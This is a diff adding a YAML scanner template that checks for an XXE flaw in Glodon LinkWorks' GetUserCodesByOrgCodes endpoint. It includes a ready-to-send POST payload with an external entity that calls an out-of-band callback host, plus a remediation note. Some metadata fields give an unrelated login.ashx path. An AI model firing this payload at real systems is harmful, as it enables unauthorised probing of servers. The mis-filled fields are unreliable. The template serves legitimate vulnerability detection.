@@ -1,0 +1,70 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3091
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /Mail/Services/EmailAccountOrgUserService.asmx/GetUserCodesByOrgCodes
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: xmlOrgCodes=%3C%3Fxml+version%3D%221.0%22+encoding%3D%22UTF-8%22+%3F%3E%3C%21DOCTYPE+root%5B%3C%21ENTITY+%25+remote+SYSTEM+%22http%3A%2F%2F$oobDomain%2F%22%3E%25remote%3B%5D%3E%3Croot%2F%3E
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-611
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+Tags:
+  - xxe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 广联达-Linkworks getusercodesbyorgcodes XXE
+    Description: |-
+      /Services/Identification/login.ashx
+      探测载荷指向反连地址（$oobDomain 由引擎按次注入），反连平台按 token 命中即判定。 依据：公知利用特征：广联达LinkWorks GetUserCodesByOrgCodes 的 xmlOrgCodes 参数被XML解析，DOCTYPE 参数实体 remote 的 SYSTEM 地址外带（公知XXE利用形态）；原文 {{interactsh-url}} 按oob约定填 http://$oobDomain/（保留URL编码外壳、$oobDomain保持字面量供生成器替换），无回显走DNS反连判定
+      目标无法出网或反连平台未配置时漏报（安全侧失败）。
+    Solution: 禁用 XML 外部实体（DTD/ENTITY）；升级解析库；对 XML 输入做过滤。
+    AffectedProducts: /Services/Identification/login.ashx
+  en:
+    Name: Linkworks XXE
+    Description: |-
+      The payload points at the OOB address ($oobDomain injected by the engine); a token callback confirms it.
+      Misses on targets without egress or when the OOB platform is not configured.
+    Solution: Disable XML external entities (DTD/ENTITY); upgrade the parser library; filter XML input.
+    AffectedProducts: Linkworks
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/lemonlove7/wiki/oy7lxfe1tnbrwas4
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
